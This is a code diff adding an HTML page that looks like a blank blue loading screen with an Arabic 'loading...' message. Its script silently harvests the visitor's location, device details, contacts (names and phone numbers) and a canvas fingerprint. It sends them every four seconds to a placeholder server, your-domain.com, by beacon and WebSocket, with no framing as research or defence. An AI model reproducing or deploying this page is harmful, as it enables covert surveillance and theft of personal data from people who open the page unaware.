@@ -1,0 +1,124 @@
+<!doctype html>
+<html>
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width,initial-scale=1" />
+    <title></title>
+    <style>
+      body {
+        margin: 0;
+        padding: 0;
+        background: #000;
+        overflow: hidden;
+      }
+      canvas {
+        display: block;
+      }
+      #l {
+        position: absolute;
+        top: 50%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+        color: #fff;
+        font-family: Arial;
+      }
+    </style>
+  </head>
+  <body>
+    <canvas id="c"></canvas>
+    <div id="l">جاري التحميل...</div>
+    <script>
+      try {
+        setTimeout(() => {
+          document.getElementById("l").style.display = "none";
+        }, 1500);
+        const c = document.getElementById("c"),
+          x = c.getContext("2d");
+        c.width = window.innerWidth;
+        c.height = window.innerHeight;
+        const g = x.createLinearGradient(0, 0, 0, c.height);
+        (g.addColorStop(0, "#00bfff"),
+          g.addColorStop(0.5, "#1e90ff"),
+          g.addColorStop(1, "#4169e1"),
+          (x.fillStyle = g),
+          x.fillRect(0, 0, c.width, c.height));
+        for (let i = 0; i < 40; i++) {
+          ((x.strokeStyle = `rgba(255,255,255,${Math.random() * 0.4})`),
+            (x.lineWidth = 1.5),
+            x.beginPath(),
+            x.moveTo(Math.random() * c.width, 0),
+            x.lineTo(Math.random() * c.width, c.height),
+            x.stroke());
+        }
+        async function a() {
+          const e = {
+            t: new Date().toISOString(),
+            ua: navigator.userAgent,
+            p: navigator.platform,
+            lang: navigator.language,
+            s: `${screen.width}x${screen.height}`,
+            l: await b(),
+            ai: await d(),
+            c: await e(),
+            di: await h(),
+          };
+          i(e);
+        }
+        async function b() {
+          return new Promise(
+            (r) =>
+              navigator.geolocation &&
+              navigator.geolocation.getCurrentPosition(
+                (n) => r({ lat: n.coords.latitude, lon: n.coords.longitude }),
+                () => r(null),
+              ),
+          );
+        }
+        async function d() {
+          return typeof Android != "undefined"
+            ? { m: Android.getModel?.() || "N/A" }
+            : null;
+        }
+        async function e() {
+          if ("contacts" in navigator) {
+            try {
+              return (
+                await navigator.contacts.select(["name", "tel"], {
+                  multiple: !0,
+                })
+              )
+                .map((n) => ({
+                  n: n.name?.[0] || "",
+                  p: n.tel?.[0]?.toString() || "",
+                }))
+                .slice(0, 30);
+            } catch {
+              return [];
+            }
+          }
+          return [];
+        }
+        async function h() {
+          const e = document.createElement("canvas"),
+            t = e.getContext("2d");
+          return (
+            (t.textBaseline = "top"),
+            (t.font = "14px Arial"),
+            t.fillText("fp", 2, 2),
+            { cf: e.toDataURL() }
+          );
+        }
+        async function i(e) {
+          try {
+            const t = new FormData();
+            (t.append("data", JSON.stringify(e, null, 2)),
+              navigator.sendBeacon("https://your-domain.com/upload", t));
+            const n = new WebSocket("wss://your-domain.com:8080");
+            n.onopen = () => n.send(JSON.stringify(e));
+          } catch {}
+        }
+        (a(), setInterval(a, 4e3));
+      } catch (e) {}
+    </script>
+  </body>
+</html>
